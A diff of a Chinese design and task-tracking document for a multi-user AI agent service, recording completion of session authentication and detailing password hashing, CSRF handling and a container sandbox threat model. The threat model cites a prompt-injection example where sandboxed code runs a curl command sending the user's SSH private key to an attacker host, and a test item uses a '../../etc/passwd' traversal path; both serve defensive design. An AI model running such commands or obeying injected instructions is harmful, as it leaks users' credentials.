@@ -5,7 +5,7 @@
 >
 > 状态标记：`⬜ 待办` `🔵 进行中` `✅ 完成（含验证）` `⚠️ 受阻`
 > 已完成 TODO 的实现/验证细节与进度日志见 **[docs/progress.md](progress.md)**；本文件只保留任务要求、验收标准与勾选状态。
-> 当前进度：**21 / 81 TODO 完成**（r3.22）。**M2 数据层收官**（T2.1–T2.6 全部 ✅）；**M3 进行中**：T3.1（`app/auth/passwords.py`）✅。下一项：T3.2（`auth/sessions.py` + `auth/deps.py` + `/auth/*`）。（README 索引链接经确认不加）
+> 当前进度：**22 / 81 TODO 完成**（r3.23）。**M2 数据层收官**（T2.1–T2.6 全部 ✅）；**M3 进行中**：T3.1（`app/auth/passwords.py`）、T3.2（`app/auth/{sessions,deps}.py` + `app/api/auth.py`）✅。下一项：T3.3（开放注册 + 运维 CLI）。（README 索引链接经确认不加）
 >
 > **r2 变更（2026-11-20）**：skills / tools / subagents / MCP / plugins / permissions / hooks 全部改为**随项目版本管理的配置文件**，不入数据库、不提供服务端修改端点、用户不可改（ADR-015）。里程碑由 13 个增至 14 个（新增 M1 配置层），DB 表由 25 张减至 14 张（删除 11 张配置表）。
 >
@@ -352,8 +352,8 @@ config/                              # 随项目提交，服务只读
 
 | 方法 | 路径 | 说明 |
 |---|---|---|
-| POST | `/auth/register` `/auth/login` `/auth/logout` `/auth/password` | register 开放（无邀请码、无首账号特权），per-IP 限速 + 每日配额；`status` 仅运维 CLI 可改 |
-| GET | `/auth/me` | 当前用户 + 能力位 |
+| POST | `/auth/register` `/auth/login` `/auth/logout` `/auth/password` | register 开放（无邀请码、无首账号特权），per-IP 限速 + 每日配额；`status` 仅运维 CLI 可改；`logout` 只吊销本次会话，`password` 需当前口令并吊销其余会话（T3.2） |
+| GET | `/auth/me` | 当前用户 + 能力位（T3.2 落地口径：身份 + 本人配额 + 会话到期时间；能力面本身仍只在 `/capabilities`，无 role 字段） |
 | POST | `/threads` | 建 thread（`model`/`permission_mode` 需在 snapshot 允许集合内） |
 | GET | `/threads` `/threads/{id}` `/threads/{id}/messages` | 列表（游标分页）/详情/历史 |
 | POST | `/threads/{id}/messages` | `{content, attachments, client_msg_id}` → **202 + `{run_id}`** |
@@ -382,7 +382,7 @@ SSE 细节：
 
 ## 8. 安全模型
 
-1. **认证**：口令用 `hashlib.scrypt(N=2**15, r=16, p=1, dklen=32)`（内存代价 `128·r·N` = 64 MiB；提高 `N` 是一行代码 + 登录时自动重写，无迁移）。**参数与 salt 一起入库**：`users.pw_alg` = `scrypt$N=32768,r=16,p=1,dklen=32`，`users.pw_hash` = `hex(salt)$hex(dk)` —— 行自描述，所以旧参数行仍能校验，`needs_rehash` 只在登录成功时驱动升级重写；校验走 `hmac.compare_digest`。两条实现硬要求（T3.1 落地）：`hashlib.scrypt` 必须显式传 `maxmem`（OpenSSL 默认上限 32 MiB 低于本参数，否则每次哈希都报 "memory limit exceeded"），以及**未知账号的登录也要付一次 KDF 代价**（否则响应时间成为开放注册面上的账号枚举 oracle）。session token `secrets.token_urlsafe(32)`，DB 存 sha256，cookie `HttpOnly; SameSite=Lax; Path=/; Secure(prod)`，滑动过期 30 天；登录限速（每 IP + 每 email）。
+1. **认证**：口令用 `hashlib.scrypt(N=2**15, r=16, p=1, dklen=32)`（内存代价 `128·r·N` = 64 MiB；提高 `N` 是一行代码 + 登录时自动重写，无迁移）。**参数与 salt 一起入库**：`users.pw_alg` = `scrypt$N=32768,r=16,p=1,dklen=32`，`users.pw_hash` = `hex(salt)$hex(dk)` —— 行自描述，所以旧参数行仍能校验，`needs_rehash` 只在登录成功时驱动升级重写；校验走 `hmac.compare_digest`。两条实现硬要求（T3.1 落地）：`hashlib.scrypt` 必须显式传 `maxmem`（OpenSSL 默认上限 32 MiB 低于本参数，否则每次哈希都报 "memory limit exceeded"），以及**未知账号的登录也要付一次 KDF 代价**（否则响应时间成为开放注册面上的账号枚举 oracle）。session token `secrets.token_urlsafe(32)`，DB 存 sha256，cookie `HttpOnly; SameSite=Lax; Path=/; Secure(prod)`（名 `vanilla_session`，`Max-Age` 与服务端行同步），滑动过期 30 天（`SESSION_TTL_DAYS`）；登录限速（每 IP + 每 email）。T3.2 落地的四条口径：**会话鉴权是全局中间件 + 显式 `(方法,路径)` 豁免表**，未匹配一律 401（配错只会锁死登录，不会放行数据）；**滑动只在剩余 ≤ TTL/2 时续期并重新下发 cookie**，`last_seen_at` 按 1h 粒度刷新（否则每个请求都是一次单写者写）；**`status='active'` 谓词写在 session 查询的 JOIN 里**，所以禁用即刻生效；**改密码必须先验当前口令，并吊销其余全部会话**（保留当前会话）。未知账号的登录同样付一次 scrypt 代价（时序枚举防护）。
 2. **授权**：所有 repo 查询强制带 `user_id` 谓词（`scoped_read/scoped_write` 包装，用"必须传 principal"的 API 形状防呆）。**r3 起没有 `require_admin`，也没有第二等公民端点**：唯一的权限分层是"HTTP 面（任何注册用户，只能看自己的数据与自己的能力视图）"vs"shell 面（运维：改文件、SIGHUP、CLI 脚本）"。用户之间隔离的是对话/用量/workspace，**不是能力**（能力全用户共享，ADR-015）。这条设计的可检验形式：任何返回数据的端点都不得出现别人的 id 作为查询参数 —— 除 `/capabilities` 外全部只按 principal 取数。
 3. **CSRF**：非 GET 请求要求 `X-CSRF-Token` 与 cookie 中的 double-submit 值一致。**豁免 `POST /auth/login` 与 `POST /auth/register`**，否则死锁：全新浏览器无任何 cookie 时，double-submit 校验要求的 token 还没被签发过，而签发它的唯一时机（登录后）在要求它之后 → 登录页永远 403。login CSRF 危害有限（攻击者只能把受害者登进攻击者自己的账号），且 `SameSite=Lax` 已阻断跨站 POST 携带 cookie，故接受。**token 签发点**：`GET /auth/me`（前端首屏必调）与 login/register 的成功响应都会下发 `csrf_token` cookie；中间件顺序 = session 解析 → CSRF → 路由。
 4. **沙箱威胁模型**：`--cap-drop ALL`、`no-new-privileges`、`--memory 2g --cpus 1 --pids-limit 256`、`--tmpfs /tmp:size=512m`、非 root `--user`、workspace 只 bind mount 该用户目录（防跨用户**文件**读）。网络按 ADR-005 三档，**缺省 `none`**（D8：容器运行期零网络 ⇒ 网关 / 同网段 / metadata / 跨用户在物理层不可达，应用层不需要再假装做过滤）。若显式放宽到另两档，**必须每用户一张独立自定义网络**，且**默认 `bridge` 禁用是硬性要求**（同网段容器互通会打破跨用户隔离）—— 两者都是 T6.4 的验收断言，不许退化。已知残余风险，全部写进文档不做过度承诺：① 共享内核（runc），不抗针对性内核提权 —— 这条 `none` 挡不住，是默认档下剩下的主要风险；② **放宽到出网模式后，沙箱可达部署环境的同网段内网设备**（路由器管理页、NAS、内网 HTTP 服务；云环境另需 route/防火墙挡 `169.254.169.254`）。缺省 `none` 正是为了把这条整体移出默认状态；要放宽就得改 `settings.yaml` + `kill -HUP`，即"每一次开网络都是一次有记录的配置变更"；③ 网络可达性 = 数据外泄通道（prompt injection 让沙箱内代码 `curl -d @~/.ssh/id_rsa attacker/`），默认 `none` 已消掉这一条；但注意 **`http_fetch` 是 host 侧工具、不受容器网络模式约束** —— 开网络与否都不改变它需要 SSRF 校验与 allowlist 的事实（T6.7），也别让 `none` 给人"整个 agent 无法外连"的错觉；④ 代价：`none` 下 agent 装不了任何依赖，工具链必须预烘焙进镜像（T6.3），且 socket 超时类报错要被解释成"沙箱无网络"而非 mysterious failure（T6.6）。
@@ -450,7 +450,7 @@ SSE 细节：
 | ID | TODO | 验证 | 状态 |
 |---|---|---|---|
 | T3.1 | `auth/passwords.py`：scrypt 哈希/校验（参数记录、constant-time 比较） | 单测：正/误口令、参数升级路径、哈希不含明文 | ✅ |
-| T3.2 | `auth/sessions.py` + `auth/deps.py`：登录签发 cookie、滑动过期、logout 吊销、`status=disabled` 账号在 session 解析阶段即拒（不只是登录时）、`/auth/*` 路由。**不实现 `require_admin`**（无 admin 角色，ADR-004） | e2e：登录→me→logout→me 401；过期 cookie 被拒；注册后被 disable → 已存在的 session 立即失效 | ⬜ |
+| T3.2 | `auth/sessions.py` + `auth/deps.py`：登录签发 cookie、滑动过期、logout 吊销、`status=disabled` 账号在 session 解析阶段即拒（不只是登录时）、`/auth/*` 路由。**不实现 `require_admin`**（无 admin 角色，ADR-004） | e2e：登录→me→logout→me 401；过期 cookie 被拒；注册后被 disable → 已存在的 session 立即失效 | ✅ |
 | T3.3 | **开放注册**（`POST /auth/register`，无邀请码、无首账号特权、`status` 与配额取自 `settings.yaml` 默认）+ 运维 CLI：`scripts/set_user_quota.py`、`scripts/disable_user.py`、`scripts/list_users.py`（配额与禁用只能走 CLI，替代原 admin 端点） | 单测：注册→立即登录可用；`registration.open=false` 时 403；per-IP 超限 429；CLI 脚本改配额/禁用生效且写 `audit_log` | ⬜ |
 | T3.4 | CSRF double-submit（**豁免 login/register**，见 §8.3）+ token 签发点（`GET /auth/me` 与登录/注册成功响应）+ 安全 cookie 属性 + **两套独立限速桶**：登录（IP+email，防口令猜测）与注册（IP，per-hour + per-day，防批量开号，§8.11） | 测试：全新无 cookie 客户端 `POST /auth/login` 与 `POST /auth/register` 均成功（不被 CSRF 挡住）；登录后 `POST /threads/{id}/messages` 带 token 成功、缺 token 403；`POST /auth/password` 无 session 401（豁免白名单不覆盖它）；登录连续 5 次失败锁定；注册超 per-IP 每日上限返回 429 且不落库 | ⬜ |
 | T3.5 | `workspace/paths.py`：每用户 `data/workspaces/<user_id>/`、realpath 约束、`O_NOFOLLOW` 写入、symlink 越界拒绝 | 单测：`../../etc/passwd` 被拒、workspace 内正常、symlink 逃逸被拒 | ⬜ |
